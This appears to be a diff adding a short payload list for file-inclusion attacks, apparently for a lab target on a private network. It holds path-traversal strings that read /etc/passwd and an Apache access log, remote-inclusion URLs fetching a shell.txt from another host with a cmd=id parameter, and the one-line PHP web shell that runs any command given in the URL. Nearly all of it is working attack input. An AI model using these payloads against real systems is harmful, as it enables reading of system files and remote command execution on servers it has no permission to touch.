@@ -1,0 +1,6 @@
+﻿# File inclusion
+../../../../etc/passwd
+../../../../var/log/apache2/access.log
+http://192.168.56.101/shell.txt
+http://192.168.56.101/shell.txt?cmd=id
+# shell.txt: <?php echo shell_exec($_GET['cmd']); ?>
